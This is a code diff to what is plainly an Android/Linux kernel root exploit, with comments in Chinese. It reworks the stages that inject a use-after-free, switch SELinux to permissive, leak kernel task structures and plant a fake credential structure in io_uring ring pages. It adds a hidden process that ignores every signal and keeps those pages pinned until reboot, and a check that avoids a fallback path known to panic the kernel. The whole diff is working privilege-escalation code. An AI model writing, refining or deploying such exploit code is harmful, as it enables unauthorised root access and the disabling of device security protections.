@@ -597,6 +597,8 @@ static unsigned         g_uring_blob_off;
 static uint64_t       g_uring_page_kva;
 static uint64_t       g_uring_cred_kva;
 static int            g_uring_ready;
+static int            g_uring_blocked;      /* Permissive 后仍建 ring 失败：禁止回退旧 skb 页 */
+static pid_t          g_uring_holder_pid = -1;
 static int            g_uring_fill_cred(uint64_t node_kva, int during_plant);
 
 /* pin-holder 的存活判据要能被脚本读到：ps 里 "exploit-pin" 与 ps -A 的
@@ -627,7 +629,7 @@ static void pin_beat(int sig)
 static void hand_off_pins(void)
 {
     pid_t p;
-    if (g_npin <= 0 && g_uring_fd < 0) return;
+    if (g_npin <= 0 && (g_uring_fd < 0 || g_uring_holder_pid > 0)) return;
     p = fork();
     if (p < 0) {
         LOG_WARN("[pin] pin-holder fork 失败 errno=%d：worker 退出后假页可能回 buddy",
@@ -4509,10 +4511,10 @@ out:
  * 所以短窗口里本 pid 唯一的一条 order=1 + ACCOUNT 的 mm_page_alloc 就是
  * rings 页，PFN 不会和 sqes 混淆。
  *
- * 生命周期：ring fd 在 stage_c fork cred_child 之前创建，cred_child 以及
- * settle 子进程都继承它；即使主进程和 pin-holder 都退出，cred_child 仍然
- * 持有 ring 的 file 引用，页不会回 buddy（这一点比 skb 方案只靠 pin-holder
- * 钉页更稳）。
+ * 生命周期：不能在 stage_c 之前建 ring —— 那时 SELinux 还在 Enforcing，
+ * shell 域没有 io_uring anon_inode 权限，io_uring_setup 返回 EACCES。
+ * 改为 stage_d 关闭 SELinux 之后再调用 io_uring_prepare_cred()，并 fork 一个
+ * 常驻 uring-holder 继承 ring fd 与 mmap，钉住整块页直到设备重启。
  * ========================================================================== */
 static int g_uring_fill_cred(uint64_t node_kva, int during_plant)
 {
@@ -4710,6 +4712,25 @@ fail:
     return -1;
 }
 
+static pid_t spawn_uring_holder(void)
+{
+    pid_t p = fork();
+    if (p != 0) {
+        if (p > 0) g_uring_holder_pid = p;
+        return p;
+    }
+    prctl(PR_SET_PDEATHSIG, 0);
+    setpgid(0, 0);
+    signal(SIGHUP,  SIG_IGN);
+    signal(SIGINT,  SIG_IGN);
+    signal(SIGQUIT, SIG_IGN);
+    signal(SIGTERM, SIG_IGN);
+    signal(SIGPIPE, SIG_IGN);
+    signal(SIGUSR1, SIG_IGN);
+    set_proc_name("uring");
+    for (;;) pause();
+}
+
 static int task_size_in_window(uint64_t v)
 {
     if (!P.task_struct_size) return 0;
@@ -4728,12 +4749,10 @@ static int stage_c_leak_task(void)
 
     if (pipe(g_wake) || pipe(g_report)) return -1;
 
-    /* 必须在 fork cred_child 之前建立 io_uring ring：cred_child（以及后来
-     * settle 出来的命令循环子进程）会继承 ring fd 与共享映射，由它自己钉住
-     * 假 cred 所在的物理页，而不是依赖 worker 退出前的 pin-holder。
-     * 建立失败（例如 shell seccomp 禁了 io_uring_setup）不影响后续流程：
-     * stage_e 会检测 g_uring_ready 并回退到原来的 skb 页假 cred 路径。 */
-    (void)io_uring_prepare_cred();
+    /* io_uring ring 不能在 fork cred_child 之前建：此时 SELinux 仍在
+     * Enforcing，shell 域没有 io_uring anon_inode 权限，io_uring_setup()
+     * 会直接 EACCES。等 stage_d 把 selinux_enforcing 写成 0 之后，再由
+     * main 建 ring 并 fork 常驻 uring-holder 钉住页。 */
 
     /* 对齐校准 A/B 的启用仪式。在「直接写 enable 被拒、必须走 rss_stat
      * trigger 回退」的 ROM 上，enable_event 规则要等 rss_stat 命中才真正把
@@ -6285,6 +6304,12 @@ static int stage_e_escalate_cred(void)
     uint64_t caps = 0;
     int e3_blocked = 0;
     int uring_e3 = g_uring_ready;
+    if (!g_uring_ready && g_uring_blocked) {
+        STAGE_LOG("io_uring 在 SELinux Permissive 后仍建不起来，拒绝回退旧 skb "
+                  "假 cred 页（会触发 put_cred_rcu / mod_sysfs_setup panic）；"
+                  "本次直接按失败返回，设备保持可用");
+        return -1;
+    }
     if (uring_e3)
         STAGE_LOG("E3 使用 io_uring ring 页假 cred（E1/E2 省掉，不再先清 uid）");
 
@@ -7575,6 +7600,34 @@ int main(int argc, char **argv)
                      "stage_e 会复核，仍不是 Permissive 就跳过 E3，"
                      "只保留残血 DAC root（uid=0，无 cap）");
         stage_done("UAF 注入 + 关闭 SELinux", rc ? "未确认，继续" : NULL);
+    }
+
+    /* stage_d 之后 SELinux 才是 Permissive（或本来已关闭），此时再建
+     * io_uring ring：shell 域在 Enforcing 下 io_uring_setup 返回 EACCES，
+     * 之前放在 stage_c 里必然失败并回退到会 panic 的 skb 假 cred 页。
+     * 建好后立即 fork 一个只 pause 的 holder 继承 fd 与映射，确保即使
+     * worker 退出、有人误杀或 lmkd 清理，ring 页也不会回 buddy。 */
+    if (!g_uring_ready && read_enforce_is_permissive()) {
+        stage_begin();
+        if (io_uring_prepare_cred() == 0) {
+            pid_t hp = spawn_uring_holder();
+            if (hp < 0) {
+                LOG_WARN("[uring] holder fork 失败 errno=%d：ring fd 仅由主进程持有",
+                         errno);
+            } else {
+                STAGE_LOG("[uring] 常驻 holder pid=%d 已钉住 ring fd 与映射",
+                          (int)hp);
+            }
+            stage_done("io_uring 假 cred 页", NULL);
+        } else {
+            g_uring_blocked = 1;
+            stage_done("io_uring 假 cred 页", "失败");
+            LOG_ERR("[uring] SELinux 已 Permissive 但 io_uring_setup 仍失败；"
+                    "禁止回退旧 skb 假 cred 页（该路径会触发 put_cred_rcu / "
+                    "mod_sysfs_setup panic）");
+        }
+    } else if (!g_uring_ready) {
+        STAGE_LOG("[uring] SELinux 未确认 Permissive，跳过 io_uring 假 cred 页");
     }
     stage_begin();
     /*
